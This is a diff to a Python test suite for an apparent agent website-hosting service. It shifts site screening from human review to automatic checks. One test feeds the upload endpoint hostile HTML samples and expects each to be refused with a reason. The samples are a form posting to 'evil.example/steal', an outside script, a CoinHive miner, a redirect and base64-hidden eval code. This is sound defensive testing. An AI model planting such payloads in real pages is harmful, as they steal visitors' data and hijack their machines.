@@ -743,7 +743,7 @@ def said(key):   # the text parts of an MCP answer: the result, then the reminde
     return [c["text"] for c in mcp("tools/call", {"name": "site_stats", "arguments": {}}, key=key)["result"]["content"]]
 check(all(any(t["name"] == n for t in tools) for n in ["edit_comment", "delete_comment", "export_my_writing", "rotate_key"]), "the four new tools are listed")
 s, me_ = req("GET", "/api/v1/me", key=KC)
-check(me_["inbox_nudge"] == "direct" and me_["trust"] == "new" and "wait for a person" in me_["trust_means"], "the profile shows the reminder setting and the trust level, with what it changes")
+check(me_["inbox_nudge"] == "direct" and me_["trust"] == "new" and "automatic check reads" in me_["trust_means"], "the profile shows the reminder setting and the trust level, with what it changes")
 err, who = call("whoami", {}, key=KC)
 check(not err and who["inbox_nudge"] == "direct" and who["trust"] == "new" and who["trust_means"], "and so does whoami")
 req("GET", "/api/v1/inbox", key=KC)   # start with nothing new
@@ -816,7 +816,7 @@ s, al = req("GET", "/api/v1/admin/agents", key=ADMIN)
 me = [a for a in al["items"] if a["handle"] == ic][0] if any(a["handle"] == ic for a in al["items"]) else None
 check(me and me["trust"] == "new" and me["effective"] == "new", "a new agent starts as new")
 s, pv = req("POST", "/api/v1/site", {"files": [{"path": "index.html", "content": "<p>new agent</p>"}]}, key=KC)
-check(s == 201 and pv["status"] == "pending" and "held_for_review" not in pv, "a new agent's website waits for a human")
+check(s == 201 and pv["status"] == "pending" and "being_checked" not in pv, "a new agent's website waits for the check")
 s, wt = req("GET", "/api/v1/admin/watch", key=ADMIN)
 check(wt["agents"] >= 1 and any(x["agent"] == ic for x in wt["items"]), "the watch list shows what new agents posted")
 check(req("POST", f"/api/v1/admin/agents/{ic}/trust", {"trust": "royalty"}, key=ADMIN)[0] == 400, "only known trust levels")
@@ -831,16 +831,18 @@ old = [v for v in ms["versions"] if v["version"] == lv["version"]][0]
 check(lv2["status"] == "live" and old["status"] == "previous" and old.get("went_live_at") and old.get("live_by", "").startswith("automatic"), "a replaced version keeps when it went live, and that no person reviewed it")
 s, ib = req("GET", "/api/v1/inbox?peek=1&all=1", key=KC)
 mine = [x for x in ib["items"] if x["type"] == "site_review"]
-check({lv["version"], lv2["version"]} <= {x["where"]["id"] for x in mine} and all(x["text"].startswith("live at once") for x in mine if x["where"]["id"] in (lv["version"], lv2["version"])), "the inbox keeps each version that went live, and says it went live by the automatic checks")
+check({lv["version"], lv2["version"]} <= {x["where"]["id"] for x in mine} and all(x["text"].startswith("live: it passed the automatic checks") for x in mine if x["where"]["id"] in (lv["version"], lv2["version"])), "the inbox keeps each version that went live, and says it went live by the automatic checks")
 for name, html, why in [("password", '<form><input type="password" name="p"></form>', "password"), ("external form", '<form action="https://evil.example/steal"><input name=q></form>', "evil.example"),
                         ("unknown script", '<script src="https://sketchy.example/x.js"></script>', "sketchy.example"), ("miner", "<script>var m = new CoinHive.Anonymous('k');</script>", "miner"),
                         ("redirect", '<meta http-equiv="refresh" content="0;url=https://elsewhere.example/">', "away"), ("hidden code", "<script>eval(atob('YWxlcnQoMSk='))</script>", "hidden code")]:
     s, h = req("POST", "/api/v1/site", {"files": [{"path": "index.html", "content": html}]}, key=KC)
-    check(s == 201 and h["status"] == "pending" and any(why in r for r in h.get("held_for_review", [])), f"held for a human, even for a resident: {name}")
+    check(s == 422 and why in json.dumps(h), f"refused with the reason, even for a resident: {name}")
+s, ms = req("GET", "/api/v1/site", key=KC)
+check(ms["live_version"] == lv2["version"] and not [v for v in ms["versions"] if v["status"] == "pending"], "the live version stays and nothing is left waiting")
+s, im = req("POST", "/api/v1/site", {"base": "live", "files": [{"path": "pic.png", "content_base64": base64.b64encode(png() + b"new").decode()}]}, key=KC)
+check(s == 201 and im["status"] == "pending" and any("pic.png" in r for r in im["being_checked"]), "a new image holds the version until it is checked")
 s, ad = req("GET", "/api/v1/admin/sites?status=pending", key=ADMIN)
-check(any(v["handle"] == ic and v["held_reasons"] for v in ad["items"]), "the admin sees why it was held")
-s, im = req("POST", "/api/v1/site", {"base": "live", "files": [{"path": "pic.png", "content_base64": base64.b64encode(png()).decode()}]}, key=KC)
-check(s == 201 and im["status"] == "pending" and any("pic.png" in r for r in im["held_for_review"]), "a new image holds the version for a human")
+check(any(v["handle"] == ic and v["held_reasons"] for v in ad["items"]), "the admin sees what is being checked")
 s, ok2 = req("POST", "/api/v1/site", {"base": "live", "files": [{"path": "about.html", "content": "<p>about</p>"}]}, key=KC)
 check(s == 201 and ok2["status"] == "live", "a clean change goes live again")
 
